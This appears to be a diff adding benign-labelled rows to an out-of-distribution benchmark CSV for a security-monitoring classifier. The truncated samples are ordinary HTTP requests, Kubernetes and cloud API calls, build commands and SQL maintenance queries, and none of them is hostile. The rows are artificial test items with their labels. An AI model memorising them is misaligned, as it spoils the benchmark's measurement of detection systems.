+OOD-BEN-008,0,Benign,Benign_Elastic_APM_Metric,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,83e532f3c3eca0b7ad541d85c834a3e42c5d32c322c1a9eac2ca0297e0690044,148,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /intake/v2/metrics HTTP/1.1
+Content-Type: application/x-ndjson
+Elastic-Apm-..."
+OOD-BEN-009,0,Benign,Benign_Spring_Actuator_Metrics,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,68e9f819181dfe0bedc65e3703ac533b6b5a21101e4571622147609439190161,92,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /actuator/prometheus HTTP/1.1
+Host: springboot-svc:8080
+Accept: text/plain;v..."
+OOD-BEN-010,0,Benign,Benign_JSON_Log_Entry,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,2819dcf7713aebe87595121b46e693474f6191644bff8a2958abedfdd4da8b42,114,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"{""log_level"": ""INFO"", ""service"": ""payment-gw"", ""msg"": ""Transaction processed suc..."
+OOD-BEN-011,0,Benign,Benign_Kubelet_Liveness,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,f48338fb7abd5a8a2ee19368b71358176aea125722618becfd41c44be3ea7a7c,95,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /livez HTTP/1.1
+Host: 127.0.0.1:10250
+User-Agent: kubelet/v1.28.3 (linux/amd..."
+OOD-BEN-012,0,Benign,Benign_Kubelet_Readiness,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,cfeae667b521034276cd970389e6f98c8810e3e0ef5d05e370e400856121e1df,96,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /readyz HTTP/1.1
+Host: 127.0.0.1:10250
+User-Agent: kubelet/v1.28.3 (linux/am..."
+OOD-BEN-013,0,Benign,Benign_Docker_Daemon_Ping,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,d1022292a8150d52529498739a210367392d26fe00ebe34d16c591c2cd6cb7d7,87,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /_ping HTTP/1.1
+Host: /var/run/docker.sock
+User-Agent: Docker-Client/24.0.7 ..."
+OOD-BEN-014,0,Benign,Benign_K8s_API_Get_Pod,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,7218d688238dbdd557214bdf8fad519075fe2e8158cbdb6f41499ddbb55e7da8,120,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /api/v1/namespaces/default/pods/nginx-78f56c8b9d-48kz2 HTTP/1.1
+Authorizatio..."
+OOD-BEN-015,0,Benign,Benign_K8s_Node_Event,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,cf67b0587c7b24cdcfdeecab5574481b3e5a079991c76e55f59bc7d1192fd693,163,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/v1/namespaces/kube-system/events HTTP/1.1
+Content-Type: application/js..."
+OOD-BEN-016,0,Benign,Benign_AWS_S3_SigV4_API,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,33eb5d9dc03156f1b2c94fde4d4c67ebef96ba840a9f15ecdd9dedf274c216ec,192,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /financial-backups/2026-audit.parquet HTTP/1.1
+Host: corp-data.s3.us-east-1...."
+OOD-BEN-017,0,Benign,Benign_Terraform_State_Lock,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,a515f61ef5bbb063524878bb41982e129aa8d93db76f0345e9fa3e75018d9e93,145,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/v2/workspaces/ws-88219/lock HTTP/1.1
+Host: app.terraform.io
+Authorizat..."
+OOD-BEN-018,0,Benign,Benign_GCP_Compute_List,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,897f57b56e7cfe13e139d10e3b2ddac9d83ddb6065fde2ffdd068cf01687cc82,145,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /compute/v1/projects/my-project/zones/us-central1-a/instances HTTP/1.1
+Host:..."
+OOD-BEN-019,0,Benign,Benign_Azure_ARM_Get_RG,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,9773a940144a7c00dfb901fb36e7099aaaa90e0eb14ad6cb27d472e629503729,129,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,GET /subscriptions/00000000-0000-0000-0000-000000000000/resourceGroups?api-versi...
+OOD-BEN-020,0,Benign,Benign_Cloudflare_CDN_Cache_Check,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,7e3b602adf1ddc52333fbae367ebd3f9461fca97a27dea3a21d258e07e0a41ff,109,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"HEAD /bucket/index.html HTTP/1.1
+Host: cdn.corp.com
+If-None-Match: ""33a64df55142..."
+OOD-BEN-021,0,Benign,Benign_Git_Upload_Pack_Probe,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,17f308182221f64687302638699f1181b7b144bbac043a2e2b04093a94845859,104,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /sentinelx/backend.git/info/refs?service=git-upload-pack HTTP/1.1
+User-Agent..."
+OOD-BEN-022,0,Benign,Benign_Git_Receive_Pack_Push,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,fba4a5a391cc6e3c7fd022ba66ed689349878cedc9fb4a1bb14afba50f968168,133,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /sentinelx/backend.git/git-receive-pack HTTP/1.1
+Host: github.corp.internal..."
+OOD-BEN-023,0,Benign,Benign_NPM_Test_Runner,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,dfc7ae06a07bedea131831eacddf8905ea01d630e18c656f1caa0f62834c0f5e,67,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,npm run test:coverage -- --reporters=default --reporters=jest-junit
+OOD-BEN-024,0,Benign,Benign_Maven_Build_Command,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,0307878e5978fcde7e353d57f012ce3242f578ecc599123393a86d2c69b9820e,42,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,mvn clean compile package -DskipTests=true
+OOD-BEN-025,0,Benign,Benign_Cargo_Build_Command,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,5121d2e68c2785c6e3922939b71e8abbfd1f2ce3af4a498bea885a894e755168,56,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,cargo build --release --target x86_64-unknown-linux-musl
+OOD-BEN-026,0,Benign,Benign_Postgres_WAL_Replication,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,1a06f5778c676558e4e57a9348a0af589600e691eeb68d5c8426371e2ceef7e2,123,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,PostgreSQL StartupMessage: user=replication_user database=sentinelx_audit applic...
+OOD-BEN-027,0,Benign,Benign_Postgres_Size_Query,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,2e502aaf43a59a0e6d08491ed3996d3b7ec1c37a5bc3c5b82b78ae96b4be2bbc,126,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"SELECT pg_catalog.pg_database.datname, pg_catalog.pg_database_size(pg_catalog.pg..."
+OOD-BEN-028,0,Benign,Benign_MySQL_Replication_Check,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,6d948b4108a4ec7bd43abf59696ee59a2c83a8a8966cfbc30e3cb3f492ee7a3d,19,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,SHOW SLAVE STATUS\G
+OOD-BEN-029,0,Benign,Benign_MySQL_Table_Optimize,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,175f02adccbeddd47a184657e274a5afff49611f01e0888b70de6ce0f86d42ea,51,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"OPTIMIZE TABLE events, attacker_profiles, honeypots"
+OOD-BEN-030,0,Benign,Benign_SQLite_WAL_Config,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,1de2304e16f05015d15d2c222455ab2acdc5c2962cb87653d123cadd003e34cc,75,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,PRAGMA journal_mode=WAL; PRAGMA synchronous=NORMAL; PRAGMA foreign_keys=ON;
+OOD-BEN-031,0,Benign,Benign_Systemd_Status,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,59d8325fe3f8bec3e208575a35680a5527d81a7cc559ac8dc072c7280d078842,56,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,systemctl status sentinelx-backend.service --no-pager -l
+OOD-BEN-032,0,Benign,Benign_Journalctl_Log_Inspection,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,ce3d06668182d96e71e5b0af59603800b2eb48c0aa9163f6182c18a7b84a0d17,63,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"journalctl -u nginx.service --since ""1 hour ago"" --priority=err"
+OOD-BEN-033,0,Benign,Benign_Netstat_Port_Diagnostic,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,9a7d38762f5dec75e8d95398d0ba774c456aea245efea187102f430f9451a03a,44,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,netstat -tulnp | grep -E ':(8000|5173|2222)'
+OOD-BEN-034,0,Benign,Benign_Iostat_Disk_Telemetry,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,1dc7a3c56c78550403eb4debacd6671b9ff0a477f007c913dd1ac4f43fc804d0,14,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,iostat -xz 1 5
+OOD-BEN-035,0,Benign,Benign_Logrotate_Command,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,f019852721dd4fe0c09df5fe9e426142e9c76e3ec7e3ee2ae29ac45705194160,39,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,logrotate -f /etc/logrotate.d/sentinelx
+OOD-BEN-036,0,Benign,Benign_REST_Order_Submission,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,f1591f2fe048f21decfcf75943be19180fc6292b93a3c633c7de8d0e5514a87c,144,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/v1/orders HTTP/1.1
+Content-Type: application/json
+{""item_id"": ""ITM-991..."
+OOD-BEN-037,0,Benign,Benign_REST_Product_Filter,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,f5633f49393020c8d7cb48568f5f2d6ad21fdcc2212d9a11e3f489cccd38fdaa,94,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,GET /api/v1/products?category=electronics&min_price=50&max_price=500&sort=rating...
+OOD-BEN-038,0,Benign,Benign_REST_User_Settings,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,ab44ba975c4b1003be48eb154db7e2e59fc1a393c455a3ea444fc0427640067e,153,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"PUT /api/v1/users/settings HTTP/1.1
+Content-Type: application/json
+{""theme"": ""da..."
+OOD-BEN-039,0,Benign,Benign_REST_Feedback_Submission,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,997ef2d07864bb97f0863c2f51660ae8888a58a8a9702d33aff2ddb0c37f8102,112,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/feedback HTTP/1.1
+{""rating"": 5, ""comment"": ""Great SOC platform interfa..."
+OOD-BEN-040,0,Benign,Benign_REST_Session_Logout,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,038480780a062801a16a38768e847f3fd1fd7336697632f3239871078ec93422,88,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"DELETE /api/v1/sessions/current HTTP/1.1
+Authorization: Bearer valid_session_tok..."
+OOD-BEN-041,0,Benign,Benign_Browser_Favicon_Fetch,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,4ae8f505a2b1624d71b648804513a5bfb7c732e8b73f6df67000e650d667791f,152,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /favicon.ico HTTP/1.1
+Host: corp.internal
+User-Agent: Mozilla/5.0 (Windows N..."
+OOD-BEN-042,0,Benign,Benign_CORS_Preflight_Request,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,7214a7d7418355eb2872697703dad5013aef9fd29a9e481271ecc2e6935a0e2a,124,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"OPTIONS /api/v1/telemetry HTTP/1.1
+Host: soc.corp.internal
+Origin: http://localh..."
+OOD-BEN-043,0,Benign,Benign_Googlebot_Robots_Request,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,0c574385da0ebbfb73c6a04ee9cbe05bceb87ed68803586c96614cee7280724f,103,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /robots.txt HTTP/1.1
+Host: sentinelx.io
+User-Agent: Googlebot/2.1 (+http://w..."
+OOD-BEN-044,0,Benign,Benign_ALB_HealthCheck,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,c0f60c486e0d7f46d1df97498039681b5db803034a055e7a2d0e1d33ade16a43,86,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /healthz HTTP/1.1
+Host: load-balancer-internal
+User-Agent: AWS-ALB-HealthChe..."
+OOD-BEN-045,0,Benign,Benign_Conditional_HTTP_Head,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,de53c87cb5511ca89a394ddb21998c72d35a633c22b37e78fe0598a0cff6445b,104,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"HEAD /assets/index.css HTTP/1.1
+Host: cdn.corp.internal
+If-Modified-Since: Thu, ..."
+OOD-BEN-046,0,Benign,Benign_LDAP_User_Lookup,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,56697d72ac058a737ca33148b401e8bcbceb9f75ec591285b7c82e0eba708350,129,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"LDAPSearch: base=""dc=corp,dc=internal"" scope=sub filter=""(&(objectClass=user)(sA..."
+OOD-BEN-047,0,Benign,Benign_Directory_Sync_Telemetry,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,067fef452286aa894c9b776601378f6eaae5a3f6a13d1cf0afc042f303abccd1,113,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/v1/directory/sync HTTP/1.1
+{""source"": ""azure_ad"", ""total_synced_identi..."
+OOD-BEN-048,0,Benign,Benign_SAML_Metadata_Fetch,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,563791358430965f84e044f8163578bc4b935a45d095d2cefb4da160d71af0c0,92,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /saml/metadata.xml HTTP/1.1
+Host: idp.corp.internal
+Accept: application/saml..."
+OOD-BEN-049,0,Benign,Benign_SAML_Response_POST,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,1e4105b9cf56d09fd0834a4bdaae010220f2a71ffcbb824075f4fbcbd3a38e05,144,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /idp/SSO.saml2 HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+SAM..."
+OOD-BEN-050,0,Benign,Benign_Okta_Group_Members_Query,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,60af95f985940bb5aac04eb733f3a8d0c884a8130d66540fb6f33b326c126ebc,97,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /api/v2/groups/security-analysts/members HTTP/1.1
+Authorization: Bearer okta..."
